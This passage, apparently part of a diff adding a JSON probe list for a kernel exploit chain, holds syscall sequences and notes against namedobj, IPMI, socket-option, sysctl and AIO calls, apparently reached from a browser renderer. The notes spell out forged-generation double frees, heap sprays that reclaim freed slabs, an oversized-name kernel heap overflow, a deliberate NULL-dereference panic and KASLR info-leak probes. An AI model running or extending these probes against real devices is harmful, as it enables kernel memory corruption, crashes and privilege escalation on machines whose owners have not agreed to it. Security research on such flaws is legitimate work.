+       1,
+       12884901888,
+       256
+      ]
+     },
+     {
+      "group": "msINV2",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "unmap",
+      "sys": 73,
+      "args": [
+       12884901888,
+       65536
+      ]
+     },
+     {
+      "group": "msGONE",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "map2",
+      "sys": 477,
+      "args": [
+       12884901888,
+       65536,
+       7,
+       4114,
+       -1,
+       0
+      ]
+     },
+     {
+      "group": "msINV3",
+      "sys": 65,
+      "args": [
+       12884901888,
+       65536,
+       2
+      ]
+     },
+     {
+      "group": "wrUAF2",
+      "sys": 4,
+      "args": [
+       1,
+       12884901888,
+       256
+      ]
+     },
+     {
+      "group": "msBIG",
+      "sys": 65,
+      "args": [
+       12884901888,
+       16777216,
+       2
+      ]
+     },
+     {
+      "group": "unmap2",
+      "sys": 73,
+      "args": [
+       12884901888,
+       65536
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P21_namedobj_gen_forge_free",
+   "rank": 110,
+   "probe": "batch",
+   "retries": 10,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "ID FORMAT: id = index | (generation<<13). Fresh create=0x9f(gen0); delete bumps gen; recreate=0x209f. Repeat delete(0x9f) is blocked (gen mismatch). FORGE the gen: after del(0x9f), issue del(0x209f), del(0x409f), ... each should pass the generation check on the SAME already-freed slot -> repeated free of the 0x18 object + 0x20 name buffer -> 32-byte freelist corruption -> panic on the following allocator churn. Then low/system ids 0,1,0x40,0x9e and OOB boundary ids as a second chance.",
+   "spec": {
+    "calls": [
+     {
+      "group": "mk",
+      "sys": 557,
+      "args": [
+       "@str:nm:32:dfobj",
+       "0x5252000000000001",
+       0
+      ]
+     },
+     {
+      "group": "delG0",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG1",
+      "sys": 558,
+      "args": [
+       8351,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG2",
+      "sys": 558,
+      "args": [
+       16543,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG3",
+      "sys": 558,
+      "args": [
+       24735,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG4",
+      "sys": 558,
+      "args": [
+       32927,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG5",
+      "sys": 558,
+      "args": [
+       41119,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG6",
+      "sys": 558,
+      "args": [
+       49311,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG7",
+      "sys": 558,
+      "args": [
+       57503,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delG8",
+      "sys": 558,
+      "args": [
+       65695,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000200",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000201",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000202",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000203",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000204",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000205",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000206",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000207",
+       0
+      ]
+     },
+     {
+      "group": "d0",
+      "sys": 558,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "d1",
+      "sys": 558,
+      "args": [
+       1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "d40",
+      "sys": 558,
+      "args": [
+       64,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "d9e",
+      "sys": 558,
+      "args": [
+       158,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "dmax",
+      "sys": 558,
+      "args": [
+       8191,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "d2000",
+      "sys": 558,
+      "args": [
+       8192,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "d32",
+      "sys": 558,
+      "args": [
+       "0xffffffff",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "dmax64",
+      "sys": 558,
+      "args": [
+       "0xffffffffffffffff",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "mk2",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x5252000000000099",
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P32_namedobj_delete_ctl",
+   "rank": 99,
+   "probe": "batch",
+   "retries": 12,
+   "hangs": 3,
+   "timeout": 25,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "calls": [
+     {
+      "group": "mk1",
+      "sys": 557,
+      "args": [
+       "@str:n1:32:ctlA",
+       "0x1111111111111111",
+       0
+      ]
+     },
+     {
+      "group": "del1",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "del2",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delbogus",
+      "sys": 558,
+      "args": [
+       2004318071,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delzero",
+      "sys": 558,
+      "args": [
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "delneg",
+      "sys": 558,
+      "args": [
+       -1,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "mk2",
+      "sys": 557,
+      "args": [
+       "@str:n2:32:ctlB",
+       "0x2222222222222222",
+       0
+      ]
+     },
+     {
+      "group": "mk3",
+      "sys": 557,
+      "args": [
+       "@str:n3:32:ctlC",
+       "0x3333333333333333",
+       0
+      ]
+     },
+     {
+      "group": "del3",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "del4",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     }
+    ]
+   },
+   "note": "Controls for the namedobj delete anomaly. Fresh process => first create id is 159. Sequence: create -> del(159) -> del(159) -> del(0x77777777) -> del(0) -> del(-1) -> create x2 -> del(159) -> del(159). If bogus ids also return 0, 558 does no validation and the earlier double-delete was a no-op. If bogus ids return -1 while del2=0, the second delete really frees again (double free). A kernel panic on a bogus id is itself an OOB/free-of-garbage finding."
+  },
+  {
+   "name": "P20_namedobj_doublefree",
+   "rank": 101,
+   "probe": "batch",
+   "retries": 10,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "SELF-CONTAINED double free: create (deterministic first id 0x9f=159 in a fresh process) -> delete(159) -> delete(159) -> 8-create spray. No cross-reload oracle needed. Evidence: every fresh process starts at 159 (P03/P04/P05).",
+   "spec": {
+    "calls": [
+     {
+      "group": "mk",
+      "sys": 557,
+      "args": [
+       "@str:nm:32:dfobj",
+       "0x5252000000000001",
+       0
+      ]
+     },
+     {
+      "group": "del1",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "del2",
+      "sys": 558,
+      "args": [
+       159,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000101",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000102",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000103",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000104",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000105",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000106",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000107",
+       0
+      ]
+     },
+     {
+      "group": "rec",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x52520000000000000108",
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P18_ipmi_null_client_panic",
+   "rank": 99,
+   "probe": "batch",
+   "retries": 400,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "622 destroy/disconnect with client_id 0 (zeroed buffer) -> documented NULL client deref (BUG_SURFACE Lead 1, measured). Deliberate panic to prove an unchecked kernel deref is reachable from the chain.",
+   "spec": {
+    "calls": [
+     {
+      "group": "d0",
+      "sys": 622,
+      "args": [
+       3,
+       "@buf:cid0:64",
+       64,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "x0",
+      "sys": 622,
+      "args": [
+       "0x520",
+       "@buf:cid1:64",
+       64,
+       "@buf:o1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "dmax",
+      "sys": 622,
+      "args": [
+       3,
+       "@bufs:cid2:64:0x7fffffff",
+       64,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P05_namedobj_double_delete",
+   "rank": 100,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "depends": [
+    "create"
+   ],
+   "note": "HIGHEST. Delete a namedobj created by P04 TWICE, then spray 8 creates. If 558 does not check generation/state, the second delete double-frees the 0x18 object + 0x20 name buffer and the spray reclaims it -> corruptible 0x18 slab. Positive = duplicate/recycled ids or a later fault. (If the renderer process restarted, del1 is ENOENT -> still informative.)",
+   "spec": {
+    "calls": [
+     {
+      "group": "del1",
+      "sys": 558,
+      "args": [
+       "$last:create:0",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "del2",
+      "sys": 558,
+      "args": [
+       "$last:create:0",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@str:nm2:32:dfobj",
+       "0x5252000000000001",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000002",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000003",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000004",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000005",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000006",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000007",
+       0
+      ]
+     },
+     {
+      "group": "recreate",
+      "sys": 557,
+      "args": [
+       "@ref:nm2",
+       "0x5252000000000008",
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P03_namedobj_oversize",
+   "rank": 98,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "557 create with name lengths 0x18/0x19/0x1a/0x20/0x40/0x100. The kernel name buffer is 0x20; a missing strlen bound turns a >0x1f name into a controlled kernel heap overflow. Positive = fault on the 0x40/0x100 creates or corrupted neighbours.",
+   "spec": {
+    "calls": [
+     {
+      "group": "n18",
+      "sys": 557,
+      "args": [
+       "@str:a18:32:AAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x5150000000000018",
+       0
+      ]
+     },
+     {
+      "group": "n19",
+      "sys": 557,
+      "args": [
+       "@str:a19:32:AAAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x5150000000000019",
+       0
+      ]
+     },
+     {
+      "group": "n1a",
+      "sys": 557,
+      "args": [
+       "@str:a1a:32:AAAAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x515000000000001a",
+       0
+      ]
+     },
+     {
+      "group": "n20",
+      "sys": 557,
+      "args": [
+       "@str:a20:64:AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x5150000000000020",
+       0
+      ]
+     },
+     {
+      "group": "n40",
+      "sys": 557,
+      "args": [
+       "@str:a40:128:AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x5150000000000040",
+       0
+      ]
+     },
+     {
+      "group": "n100",
+      "sys": 557,
+      "args": [
+       "@str:a100:288:AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+       "0x5150000000000100",
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P12_sysctl_leaks",
+   "rank": 95,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "sysctl a spread of kern.*/hw.* MIBs into 0xAA-filled 64-byte buffers. Looks for kernel pointers or uninitialised padding leaked into user memory (KASLR/heap info leak). PROBE_BUF hex shows the copyout; len* shows the true returned size.",
+   "spec": {
+    "calls": [
+     {
+      "group": "k_ostype",
+      "sys": 202,
+      "args": [
+       "@mib:m1:1:1",
+       2,
+       "@bufx:b1:64",
+       "@len64:l1:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "k_osrelease",
+      "sys": 202,
+      "args": [
+       "@mib:m2:1:2",
+       2,
+       "@bufx:b2:64",
+       "@len64:l2:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "k_osrevision",
+      "sys": 202,
+      "args": [
+       "@mib:m3:1:3",
+       2,
+       "@bufx:b3:64",
+       "@len64:l3:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "k_version",
+      "sys": 202,
+      "args": [
+       "@mib:m4:1:4",
+       2,
+       "@bufx:b4:64",
+       "@len64:l4:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "k_hostname",
+      "sys": 202,
+      "args": [
+       "@mib:m5:1:10",
+       2,
+       "@bufx:b5:64",
+       "@len64:l5:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "k_boottime",
+      "sys": 202,
+      "args": [
+       "@mib:m6:1:21",
+       2,
+       "@bufx:b6:64",
+       "@len64:l6:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "hw_machine",
+      "sys": 202,
+      "args": [
+       "@mib:m7:6:1",
+       2,
+       "@bufx:b7:64",
+       "@len64:l7:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "hw_model",
+      "sys": 202,
+      "args": [
+       "@mib:m8:6:2",
+       2,
+       "@bufx:b8:64",
+       "@len64:l8:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "hw_ncpu",
+      "sys": 202,
+      "args": [
+       "@mib:m9:6:3",
+       2,
+       "@bufx:b9:64",
+       "@len64:l9:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "hw_physmem",
+      "sys": 202,
+      "args": [
+       "@mib:m10:6:5",
+       2,
+       "@bufx:b10:64",
+       "@len64:l10:64",
+       0,
+       0
+      ]
+     },
+     {
+      "group": "hw_pagesize",
+      "sys": 202,
+      "args": [
+       "@mib:m11:6:7",
+       2,
+       "@bufx:b11:64",
+       "@len64:l11:64",
+       0,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P17_setsockopt_optlen",
+   "rank": 94,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "Open an AF_INET6 dgram socket then setsockopt(IPPROTO_IPV6, optname, buf, len) across optnames with oversized/odd lens acting on 0xAA buffers. Kernels frequently trust optlen into fixed KIP option blocks -> heap overflow/under-init lead. Positive = fault or Corrupted option state on a later getsockopt.",
+   "spec": {
+    "calls": [
+     {
+      "group": "sock",
+      "sys": 97,
+      "args": [
+       28,
+       2,
+       0
+      ]
+     },
+     {
+      "group": "so46_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       46,
+       "@bufx:so46:256",
+       256
+      ]
+     },
+     {
+      "group": "so47_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       47,
+       "@bufx:so47:256",
+       256
+      ]
+     },
+     {
+      "group": "so48_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       48,
+       "@bufx:so48:256",
+       256
+      ]
+     },
+     {
+      "group": "so49_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       49,
+       "@bufx:so49:256",
+       256
+      ]
+     },
+     {
+      "group": "so50_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       50,
+       "@bufx:so50:256",
+       256
+      ]
+     },
+     {
+      "group": "so51_large",
+      "sys": 105,
+      "args": [
+       5,
+       41,
+       51,
+       "@bufx:so51:256",
+       256
+      ]
+     },
+     {
+      "group": "so_readback",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       50,
+       "@bufx:rb50:64",
+       "@len64:rbl50:64"
+      ]
+     },
+     {
+      "group": "close",
+      "sys": 6,
+      "args": [
+       5
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P13_getsockopt_ipv6",
+   "rank": 93,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "Open one AF_INET6 dgram socket (fd 5) then getsockopt over the IPV6 option range into 0xAA buffers. Classic uninitialised-copyout leak source; looks for pointer-shaped data or untouched tail bytes.",
+   "spec": {
+    "calls": [
+     {
+      "group": "sock",
+      "sys": 97,
+      "args": [
+       28,
+       2,
+       0
+      ]
+     },
+     {
+      "group": "opt46",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       46,
+       "@bufx:g46:64",
+       "@len64:gl46:64"
+      ]
+     },
+     {
+      "group": "opt47",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       47,
+       "@bufx:g47:64",
+       "@len64:gl47:64"
+      ]
+     },
+     {
+      "group": "opt48",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       48,
+       "@bufx:g48:64",
+       "@len64:gl48:64"
+      ]
+     },
+     {
+      "group": "opt49",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       49,
+       "@bufx:g49:64",
+       "@len64:gl49:64"
+      ]
+     },
+     {
+      "group": "opt50",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       50,
+       "@bufx:g50:64",
+       "@len64:gl50:64"
+      ]
+     },
+     {
+      "group": "opt51",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       51,
+       "@bufx:g51:64",
+       "@len64:gl51:64"
+      ]
+     },
+     {
+      "group": "opt52",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       52,
+       "@bufx:g52:64",
+       "@len64:gl52:64"
+      ]
+     },
+     {
+      "group": "opt53",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       53,
+       "@bufx:g53:64",
+       "@len64:gl53:64"
+      ]
+     },
+     {
+      "group": "opt54",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       54,
+       "@bufx:g54:64",
+       "@len64:gl54:64"
+      ]
+     },
+     {
+      "group": "opt55",
+      "sys": 118,
+      "args": [
+       5,
+       41,
+       55,
+       "@bufx:g55:64",
+       "@len64:gl55:64"
+      ]
+     },
+     {
+      "group": "close",
+      "sys": 6,
+      "args": [
+       5
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P08_ipmi_destroy_double",
+   "rank": 90,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "CORRECTED ABI: IPMI identifies clients by NAME string at param[0], not by the returned id (ref kernel.js: destroy passes create_param/name). create(name) -> destroy(name) -> destroy(name). If the first destroy frees/removes without clearing the name mapping, the second relookup double-frees the client object -> kernel panic (POCs/07 dominant outcome).",
+   "spec": {
+    "calls": [
+     {
+      "group": "create",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:nm:64:aggr_ipmi",
+       64,
+       "@buf:cid:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "des1",
+      "sys": 622,
+      "args": [
+       3,
+       "@ref:nm",
+       64,
+       "@buf:o1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "des2",
+      "sys": 622,
+      "args": [
+       3,
+       "@ref:nm",
+       64,
+       "@buf:o2:64",
+       64,
+       0
+      ]
+     }
+    ]
+   },
+   "retries": 12
+  },
+  {
+   "name": "P07_ipmi_double_disconnect",
+   "rank": 88,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "CORRECTED ABI: disconnect also takes the client NAME string at param[0]. create(name) -> disconnect(name) -> disconnect(name).",
+   "spec": {
+    "calls": [
+     {
+      "group": "create",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:nm:64:aggr_ipmi",
+       64,
+       "@buf:cid:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "disc1",
+      "sys": 622,
+      "args": [
+       "0x520",
+       "@ref:nm",
+       64,
+       "@buf:o1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "disc2",
+      "sys": 622,
+      "args": [
+       "0x520",
+       "@ref:nm",
+       64,
+       "@buf:o2:64",
+       64,
+       0
+      ]
+     }
+    ]
+   },
+   "retries": 12
+  },
+  {
+   "name": "P09_ipmi_teardown_orders",
+   "rank": 85,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "Two independent clients: (a) destroy then disconnect, (b) disconnect then destroy. Maps teardown ordering; a 0 on the second op against a freed object is a UAF/double-free lead.",
+   "spec": {
+    "calls": [
+     {
+      "group": "cA_create",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:pA:64:aggr_ipmiA",
+       64,
+       "@bufs:cidA:64:0x7fffffff",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cA_destroy",
+      "sys": 622,
+      "args": [
+       3,
+       "@ref:cidA",
+       64,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "cA_disconnect",
+      "sys": 622,
+      "args": [
+       "0x520",
+       "@ref:cidA",
+       64,
+       "@buf:oA:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cB_create",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:pB:64:aggr_ipmiB",
+       64,
+       "@bufs:cidB:64:0x7fffffff",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cB_disconnect",
+      "sys": 622,
+      "args": [
+       "0x520",
+       "@ref:cidB",
+       64,
+       "@buf:oB:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cB_destroy",
+      "sys": 622,
+      "args": [
+       3,
+       "@ref:cidB",
+       64,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P04_namedobj_create4",
+   "rank": 82,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "PRODUCER for P05. Create 4 namedobjs and publish their ids as create:0..3. Values are tagged so a stray read of the stored 64-bit value is visible.",
+   "spec": {
+    "calls": [
+     {
+      "group": "create",
+      "sys": 557,
+      "args": [
+       "@str:nm:32:dfobj",
+       "0x5150000000000101",
+       0
+      ]
+     },
+     {
+      "group": "create",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x5150000000000102",
+       0
+      ]
+     },
+     {
+      "group": "create",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x5150000000000103",
+       0
+      ]
+     },
+     {
+      "group": "create",
+      "sys": 557,
+      "args": [
+       "@ref:nm",
+       "0x5150000000000104",
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P06_ipmi_create",
+   "rank": 78,
+   "probe": "ipmi_create",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "622 cmd 2 create_client. Establishes reachability and captures the kernel client_id (ret=0 + nonzero id). Producer for any future in-chain client-id use.",
+   "spec": {
+    "count": 1
+   }
+  },
+  {
+   "name": "P16_ipmi_cmd_map",
+   "rank": 72,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "RISKY: probe unknown IPMI commands 1,4,5,0x401,0x521,0x600 with valid bufs. Maps the dispatcher; a command that mishandles its request is a direct bug lead. Excludes cmd 0/2/3/0x520 (auth/state/NULL-deref).",
+   "timeout": 35,
+   "hangs": 3,
+   "spec": {
+    "calls": [
+     {
+      "group": "cmd1",
+      "sys": 622,
+      "args": [
+       1,
+       "@buf:i1:64",
+       64,
+       "@buf:o1:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cmd4",
+      "sys": 622,
+      "args": [
+       4,
+       "@buf:i4:64",
+       64,
+       "@buf:o4:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cmd5",
+      "sys": 622,
+      "args": [
+       5,
+       "@buf:i5:64",
+       64,
+       "@buf:o5:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cmd401",
+      "sys": 622,
+      "args": [
+       "0x401",
+       "@buf:i401:64",
+       64,
+       "@buf:o401:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cmd521",
+      "sys": 622,
+      "args": [
+       "0x521",
+       "@buf:i521:64",
+       64,
+       "@buf:o521:64",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "cmd600",
+      "sys": 622,
+      "args": [
+       "0x600",
+       "@buf:i600:64",
+       64,
+       "@buf:o600:64",
+       64,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P02_namedobj_create8",
+   "rank": 68,
+   "probe": "namedobj_create",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "557 create x8 via the dedicated probe. Re-confirms the id base on a fresh process and the NAMEDOBJ dump. Independent of P04.",
+   "spec": {
+    "count": 8
+   }
+  },
+  {
+   "name": "P10_ipmi_connect",
+   "rank": 64,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "create -> connect(0x400) using the client_id buffer as request. If connect blocks without a server, the boot hangs -> that is the H5 precondition. Request layout is deliberately minimal; fill from POCs/07-ipmi-h5-double-free.md before reading too much into the return.",
+   "timeout": 35,
+   "hangs": 3,
+   "spec": {
+    "calls": [
+     {
+      "group": "create",
+      "sys": 622,
+      "args": [
+       2,
+       "@str:param:64:aggr_ipmi",
+       64,
+       "@bufs:cid:64:0x7fffffff",
+       64,
+       0
+      ]
+     },
+     {
+      "group": "connect",
+      "sys": 622,
+      "args": [
+       "0x400",
+       "@ref:cid",
+       64,
+       "@buf:cout:64",
+       64,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "name": "P11_aio_surface",
+   "rank": 55,
+   "probe": "batch",
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "note": "aio_init then the aio_* family with zeroed args. 14.00 patched aio_multi_wait, but sibling calls (multi_delete/poll/get_data/cancel) may still mishandle state. Reachability + errno map first.",
+   "spec": {
+    "calls": [
+     {
+      "group": "aio_init",
+      "sys": 670,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "aio_multi_delete",
+      "sys": 662,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "aio_multi_wait",
+      "sys": 663,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "aio_multi_poll",
+      "sys": 664,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "aio_get_data",
+      "sys": 665,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     },
+     {
+      "group": "aio_multi_cancel",
+      "sys": 666,
+      "args": [
+       0,
+       0,
+       0,
+       0,
+       0,
+       0
+      ]
+     }
+    ]
+   }
+  },
+  {
